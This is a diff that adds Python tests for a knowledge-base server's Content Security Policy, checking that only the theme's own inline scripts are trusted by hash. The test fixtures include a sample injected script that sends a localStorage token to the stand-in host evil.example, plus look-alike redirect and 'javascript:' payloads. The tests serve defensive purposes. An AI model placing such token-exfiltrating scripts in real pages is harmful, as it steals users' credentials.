@@ -166,6 +166,52 @@ def main():
     r0 = urllib.request.urlopen(base + "/index.html", timeout=5)
     check(r0.headers.get("X-Content-Type-Options") == "nosniff" and r0.headers.get("X-Frame-Options") == "SAMEORIGIN"
           and r0.headers.get("Referrer-Policy") == "same-origin", "pages: nosniff · no foreign framing · no path in the Referer")
+
+    print("\n[content security policy: scripts by hash]")
+    import base64, hashlib
+    import csp, kitconf
+    sha = lambda js: "'sha256-" + base64.b64encode(hashlib.sha256(js.encode()).digest()).decode() + "'"
+    T1 = 'var palette=__md_get("__palette");if(palette&&palette.color){}'
+    T2 = lambda up: f'__md_scope=new URL("{up}",location),__md_hash=e=>e'
+    EVIL, RED = 'new Image().src="//evil.example/?t="+localStorage.kb_token', 'location.replace("AGENTS.html"+location.hash)'
+    head = lambda up, t1=T1: f"<html><head><script>{T2(up)}</script></head><body><script>{t1}</script>"
+    pages = {"404.html": head("/"), "garden/note.html": head("..") + f'<script>{EVIL}</script><script type="application/json">{{}}</script><script>{RED}</script>',
+             "garden/deep/index.html": head("../.."), "work/a/mock/p.html": f"<script>{EVIL}</script>",
+             "work/a/mock/from_md.html": head("../../..") + f"<script>{EVIL}</script>", "work/a/b/mock/p.html": f"<script>{EVIL}</script>"}
+    for rel, txt in pages.items():
+        (site / rel).parent.mkdir(parents=True, exist_ok=True)
+        (site / rel).write_text(txt)
+    pub0, kitconf.HTML_PUBLISH = kitconf.HTML_PUBLISH, ["work/*/mock"]
+    hdr = lambda path, name="Content-Security-Policy": urllib.request.urlopen(base + path, timeout=5).headers.get(name)
+    ssrc = lambda path: next(d for d in hdr(path).split("; ") if d.startswith("script-src ")).split()[1:]
+    s = ssrc("/garden/note.html")
+    check(set(s) == {"'self'", sha(T1), sha(T2("..")), sha(RED)}, f"note page: own + theme scripts by hash, a slipped-in script gets none, no unsafe-inline ({len(s)} sources)")
+    check(sha(T2("../..")) in ssrc("/garden/deep/"), "a folder url -> its index.html's policy")
+    check("'unsafe-inline'" in ssrc("/work/a/mock/p.html"), "html_publish folder: your own html keeps inline scripts")
+    for path, why in (("/work/a/mock/from_md.html", "a note rendered into that folder"), ("/work/a/b/mock/p.html", "`*` = one folder level")):
+        check("'unsafe-inline'" not in ssrc(path) and sha(EVIL) not in ssrc(path), f"... but not {why}")
+    try:
+        urllib.request.urlopen(base + "/nope.html", timeout=5); h404 = ""
+    except urllib.error.HTTPError as e:
+        h404 = e.headers.get("Content-Security-Policy", "")
+    check(sha(T2("/")) in h404, "the 404 page carries its own policy")
+    check(hdr("/api/ping") is None, "json replies carry none")
+    T9 = T1 + "/* v2 */"
+    for rel, want in (("garden/note.html", False), ("404.html", True)):          # theme upgrade, page first, then 404.html
+        (site / rel).write_text(head(".." if "note" in rel else "/", T9))
+        os.utime(site / rel, ns=(time.time_ns() + 9_000_000_000,) * 2)
+        check((sha(T9) in ssrc("/garden/note.html")) is want, f"theme upgrade, {rel} rebuilt -> {'allowed' if want else 'still strict (the old 404.html does not know it)'}")
+    for bad in ('__md_scope=new URL("//evil.example",location),x=1', 'location.replace("javascript:alert(1)")', RED + ";" + EVIL, T1 + ";" + EVIL):
+        check(sha(bad) not in csp.policy(f"<script>{bad}</script>", csp.theme_scripts(head("/"))), f"look-alike not trusted: {bad[:44]}")
+    src = (Path(kbserve.__file__).resolve().parent.parent / "site" / "hooks" / "kb_md.py").read_text(encoding="utf-8").split("\n")
+    i, hook = next(i for i, l in enumerate(src) if l.startswith("_OWN_JS")), {}
+    exec("import re\n" + next(l for l in src if l.startswith("_SAFE_URL")) + "\n" + "\n".join(src[i:i + 2]), hook)
+    check(hook["_OWN_JS"].pattern == csp.OWN_JS.pattern, "redirect shape = the markdown hook's (one rule, two copies)")
+    app.csp_mode = "report"
+    check(hdr("/garden/note.html") is None and "script-src" in hdr("/garden/note.html", "Content-Security-Policy-Report-Only"), "ONETHING_CSP=report -> report-only header")
+    app.csp_mode = "off"
+    check(hdr("/garden/note.html") is None, "ONETHING_CSP=off -> no header")
+    app.csp_mode, kitconf.HTML_PUBLISH = "enforce", pub0
     st, j = req(base, "/api/grep?q=" + "a" * (kbserve.MAX_Q + 1))
     check(st == 400, f"grep: q > {kbserve.MAX_Q} chars -> 400")
     for _ in range(4):
